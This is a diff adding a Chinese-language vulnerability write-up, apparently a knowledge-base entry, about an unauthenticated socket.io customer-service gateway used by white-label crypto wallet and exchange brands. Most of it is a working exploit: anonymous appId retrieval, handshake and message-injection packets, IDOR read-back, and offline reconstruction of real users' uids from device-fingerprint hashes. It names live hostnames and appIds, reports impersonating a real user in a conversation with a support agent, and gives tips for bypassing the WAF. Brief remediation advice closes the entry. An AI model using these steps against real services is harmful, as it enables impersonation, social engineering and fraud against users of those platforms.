@@ -1,0 +1,166 @@
+# 白标交易所/钱包客服网关 socket.io /im/user 零鉴权：任意 userid 匿名写消息并持久化
+
+> 本文写「写侧」原语与脱离 /customer_api 前缀的第二入口；
+> 读侧（getPage 任意 userId 直读、getAgents 名单泄露）的完整判据与阴性对照见知识库
+> `hdpay-customer-api-tourists-getpage-getagents-unauth-idor`（id=39521），
+> 365 钱包实例（uid=SHA256(设备指纹) 可离线构造、可规模化批量读）见 `whitelabel-wallet-customer-api-tourists-unauth-idor-365walle`（id=39606）。
+> 同一套网关构建被多个白标品牌复用（HDPay、KDpay、365 钱包 …），换品牌只是换 appName 与客服域名；见文末「多品牌实例」。
+> 入口不一定只在「客服域」：主站域根路径同样可能直接暴露 /socket.io（见 §5）。
+
+## 前置
+- 目标域 443 可达；零账号 / 零 Cookie / 零 Token
+- 后端是 engine.io v3（socket.io 2.x 线上协议）：`EIO=3&transport=polling&b64=1`
+- 入口有两类：
+  1) **主站域根路径** `/socket.io/`（不需要 /customer_api 前缀，也不需要该域有 tourists/** 读口；appid 从 /pc.html 内嵌客服 JS/bundle 里 grep `appid|customer_api|chatMessage|tourists` 取）
+  2) 客服 iframe / 「Call」链接 301 跳转到的**独立客服域**，其 `/client/chatMessage/tourists/**` 免鉴权，且不带 `/customer_api` 前缀（带前缀的域上 `/socket.io/` 仍走根路径，别加前缀）
+- 主站写入与客服域写入可能落在**同一个消息库**：换任一兄弟域/ingress 的 getPage 即可回读（§5）
+- 本机有系统代理/TUN 时先 `--noproxy '*'`，否则代理错误页会造出假 200
+
+## 0) 匿名拿租户 appId（客服域可用；主站可能无此接口，改从 bundle 扒）
+GET /client/chatMessage/tourists/getAppId?appName=<tenant> HTTP/1.1
+Host: <HOST>
+
+-->
+HTTP/1.1 200
+{"code":0,"msg":"成功","data":"<appId>","success":true}
+
+租户键 oracle：appName 缺失 → {"code":-1,"msg":"appName can not be null"}；appName 写错 → appName error。
+（若该域以 /customer_api 为明文白名单前缀，则改为 `/customer_api/client/chatMessage/tourists/getAppId?appName=<tenant>`，下面同族接口亦然。）
+
+## 1) 读侧确认（可选）
+同域同族接口同样零鉴权：
+- GET /client/chatMessage/tourists/getAgents?appName=<tenant> → data[] 含 name / id(agentId) / headImg / status
+- GET /client/chatMessage/tourists/getPage?appId=<appId>&userId=1&pageNum=1&pageSize=3 → code=0 返回他人会话
+  （365 钱包实例上 appId 可省：GET /customer_api/client/chatMessage/tourists/getPage?userId=<uid>&pageNum=1&pageSize=50 直接可用）
+（详细判据、阴性对照、白名单边界见 id=39521）
+
+## 2) socket.io 匿名连接（EIO=3 polling）
+UID="$(date +%s%3N)$(openssl rand -hex 16)"    # 自选 userid：13 位毫秒时间戳 + 32 位 hex
+                                               # 冒充真实用户时换成目标 uid（见 §4）
+
+# 2.1 握手
+GET /socket.io/?EIO=3&transport=polling&b64=1&appid=<appId>&userid=<UID> HTTP/1.1
+Host: <HOST>
+
+-->
+HTTP/1.1 200
+113:0{"sid":"<sid>","upgrades":["websocket"],"pingInterval":25000,"pingTimeout":60000}
+
+# 2.2 进入业务命名空间 /im/user（必须回 ok 再继续）
+POST /socket.io/?EIO=3&transport=polling&b64=1&sid=<sid> HTTP/1.1
+Host: <HOST>
+Content-Type: text/plain;charset=UTF-8      # form-urlencoded 亦可
+
+40/im/user?appid=<appId>&userid=<UID>
+
+-->
+HTTP/1.1 200
+ok
+
+# 2.3 发消息事件（同时开一个 GET long-poll 读推送）
+POST /socket.io/?EIO=3&transport=polling&b64=1&sid=<sid> HTTP/1.1
+Host: <HOST>
+Content-Type: text/plain;charset=UTF-8
+
+42/im/user,["message",{"appid":"<appId>","userid":"<UID>","type":"message","msgtype":"text","message":"ARTEX_write_1795069796"}]
+
+-->
+HTTP/1.1 200
+ok
+# long-poll 侧同时收到（实测）：
+#   42/im/user,["status",{"agentUser":{"agentname":"<坐席昵称>","agentno":"..."}}]      ← 服务端已分配真人坐席
+#   42/im/user,["message",{"username":"游客_xxxxxx","userType":1,"message":"ARTEX_write_..."}]
+
+## 3) 读回证明落库（唯一可靠判据）
+GET /client/chatMessage/tourists/getPage?appId=<appId>&userId=<UID>&pageNum=1&pageSize=5 HTTP/1.1
+Host: <HOST>
+
+-->
+HTTP/1.1 200
+{"code":0,"msg":"成功","data":{"content":[{
+  "id":"2b1dfd7a5bea46ea9ddd296fd09ecd0f",
+  "username":"游客_xxxxxx",
+  "creater":"<UID>",
+  "userType":1,
+  "msgtype":"text",
+  "message":"ARTEX_write_1795069796",
+  "createtime":1795069796000,
+  "dateString":"2026-11-19 14:29:56"
+}],"totalElements":1}}
+
+## 判据
+两次 POST 均回 ok，且 getPage 独立读回同一条 message、`creater == <UID>`、`createtime` 为当前毫秒时间戳 → 写入已持久化。
+若 long-poll 收到 `{"status":{"agentUser":{"agentname":...}}}`，说明消息已进入真实坐席会话，杀伤力更强。
+
+## 阴性对照（很重要，判据必须以回读为准）
+- 全新 sid，不发 `40` 直接发 `42` → 回 ok，但 getPage 返回 `data:null`
+- `40` 绑 uidA、`42` 体内 userid=uidB → 双方均 `data:null`（服务端静默丢弃）
+- userid 不是该部署要求的形态（本主站/KDpay 要求「13 位毫秒时间戳 + 32 位 hex」，如 `ctrlC1795069841` 不合规）→ 回 ok，但 `data:null`
+- 改回合法形态立即成功
+- 另一 canary uid 收不到任何推送帧（证明确实按 uid 路由）
+→ **单看 "ok" 会误判**；"ok" 只是传输层收包确认，不代表落库。
+
+## 4) 冒充真实游客（365 钱包实例的核心增量）
+该产品访客 uid 是纯客户端确定性哈希，无盐、无时间因子、无服务端因子：
+```js
+uid = SHA256(`${deviceName}_${osVersion}_${osName}_${screen.width*dpr}_${screen.height*dpr}_${tz}`)
+```
+- 宽高是 CSS px × dpr 后的物理像素（iPhone 390×3=1170），时区形如 `+08:00`
+- 同一设备永远同一 uid → **可离线构造**，也可直接从前端 bundle 读出算法，或用 getPage IDOR 读到线上真实 uid
+- 拿到真实 uid 后按 §2 建连并投递 42，服务端不校验该 uid 的归属，消息以该游客昵称（如 `游客_qQVnei`）进入其与真人坐席的会话并落库
+- 实测（365 钱包 / c5c.bci330.com，appId=Cs7JFztj4lWTvQZh）：匿名无 Cookie/Token，以真实用户 uid `841aacfa...`（曾向坐席「蜻蜓队长」申诉账号异常）建连 → 40 ok → 42 ok → long-poll 收到 agent 分配与消息回显 → getPage 回读 marker，username=游客_qQVnei、userType=1
+- 该 uid 形态为 64 hex，直接当 userid 传，**不需要**再拼 13 位毫秒前缀（部署差异，见失败原因）
+
+## 5) 主站域直连 + 跨主机共享消息库（finding 772 增量）
+服务端客服总线不一定只挂在独立客服域上——主站域根路径也接受 engine.io 握手，且与各 chat ingress 共用同一消息库：
+
+```
+# 主站网域（www/主资产域）直接握手，零 Cookie/Token
+GET https://<MAIN_HOST>/socket.io/?EIO=3&transport=polling&b64=1&appid=<appId>&userid=<13位毫秒+32hex>
+  → 200 113:0{"sid":"<sid>","upgrades":["websocket"],"pingInterval":25000,"pingTimeout":60000}
+POST 同 sid，body: 40/im/user?appid=<appId>&userid=<UID>        → 200 ok
+POST 同 sid，body: 42/im/user,["message",{"appid":"<appId>","userid":"<UID>","type":"message","msgtype":"text","message":"ARTEXMAIN_<ts>"}]
+  → 200 ok（long-poll 同会话收到 status 坐席分配 + message 回显）
+
+# 主站本身没有 tourists/** 读口时，换任一 chat ingress 回读（同一库的证据）
+GET https://<CHAT_HOST>/client/chatMessage/tourists/getPage?appId=<appId>&userId=<UID>&pageNum=1&pageSize=5
+  → 200 {"code":0,"data":{"totalElements":1,"content":[{"message":"ARTEXMAIN_<ts>","creater":"<UID>"}]}}
+```
+
+实测（主站 vnolth0w.mtmfxyme.wang，appId=E6SsLnWFEnTMCYpd，uid=1795080510078a244f70022a26e227d2ccd9c7f056192）：
+- 匿名握手 200 / 117B；40 ok；42 ok；同 uid 的第二个客户端在**主站与兄弟域 dhtjpa8u.jlvrwgne.link 两侧都收到** status/message 推送
+- 兄弟域 getPage 独立回读 marker、creater=所用 uid → 主站写入 + 三台 chat ingress 读取 = 同一消息库
+- 该站真实访客 uid = 13 位毫秒 + **随机 UUIDv4**（前端 localStorage），不可预测 → 只能向自选 uid 造会话，无法冒充特定真实用户读其会话，故定 medium（对比 365 钱包 SHA256 设备指纹可离线构造 → high）
+- 价值：即使独立客服域被下线/换域/WAF 拦，主站 /socket.io 仍是同一后端的旁路入口；也是「跨主机同库」的证明手法（写一处、另一处读）
+
+## 失败常见原因
+- EIO 版本错（用 EIO=4 / 未加 b64=1）→ 握手失败
+- 漏 appid / userid 查询参数
+- 40 包未回 ok 就发 42
+- uid 形态不合规 → 静默丢弃（各部署略有差异：KDpay / 主站要求 13 位毫秒+32hex；HDPay 实例用 10 位秒级+32hex 亦可；365 钱包用 64 hex 设备指纹哈希）
+- 用 /customer_api 前缀打该域的 /socket.io/ → 被 WAF 拦；直通域走根路径 /client/chatMessage/** 与 /socket.io/
+- 打的是主站 SPA 的其它路径而非 `/socket.io/`；或客服域已更换
+- 平台代理节点 TLS reset → --noproxy '*' 或换节点
+
+## 影响与边界
+- 匿名以任意 userid 向任意 appId 会话写入消息（冒充访客污染会话、向客服席投递伪造消息）
+- 与读侧组合可先读后写；uid 不可预测时默认风险是「向自选 uid 造会话」（medium）
+- 一旦拿到真实 uid（IDOR 读或设备指纹哈希离线构造），即为**冒充特定真实用户向其与真人坐席的会话注入消息**，客服端视图正常显示该用户昵称，可用于社会工程、申诉/工单上下文劫持（high）
+- 证伪条件：任意 userid 建连返回 44/401、或 42 投递后 getPage 回读不到 marker（total=0）、或同 uid 第二客户端收不到回显
+
+## 多品牌实例（2026-11-19 同日四实例实测）
+| 品牌/实例 | appName / appId | 入口形态 | 结果 |
+|---|---|---|---|
+| HDPay 系 | `hd` | Call 入口 301 → 新客服域（EdgeOne 前置） | 握手/40/42/getPage 全通，落库 |
+| KDpay | `KDpay` | 三个客服域（EdgeOne 443 / GCP LB+阿里云WAF 80 / Cloudflare 443） | 三域实为同一后端同一业务库；`--resolve` 打 80 口源 IP 亦通 |
+| 365 钱包 | appId `Cs7JFztj4lWTvQZh` | c5c.bci330.com（Cloudflare 前置），H5 客服 iframe | 零凭证全通；以真实游客 uid 冒充，收到坐席分配与消息回显，落库 |
+| 主站直连 | appId `E6SsLnWFEnTMCYpd` | 主资产域根路径 `/socket.io/`，读口在兄弟域 | 握手/40/42 全通，兄弟域 getPage 跨主机回读成功；真实 uid 随机不可预测 → medium |
+
+- KDpay 的 `appId` 匿名可取：`getAppId?appName=KDpay` → `{"code":0,"data":"<appId>"}`。
+- 365 钱包 uid = SHA256(设备指纹)，与读侧条目 kb#39606 同一算法，可离线构造后在写侧直接冒充。
+- 多入口识别要点：多个域返回同一 appId、同一 getPage 数据、同一条写入 → 同一客服集群；其中一个被 WAF/CDN 拦时换另一个入口即可。
+
+## 修复建议
+- /im/user 命名空间接入时强制校验访客票据，票据与 userid 绑定，不接受客户端自选 userid（主站与客服域要一并接入）
+- getAppId 若需保留，加签名或限流；getAgents/getPage 移出免鉴权白名单并做 userId ↔ 票据绑定
+- 访客 uid 不应由纯客户端设备指纹或纯随机本地值决定（前者可离线复现即等于可冒充，后者不可预测但也意味着可任意造号）
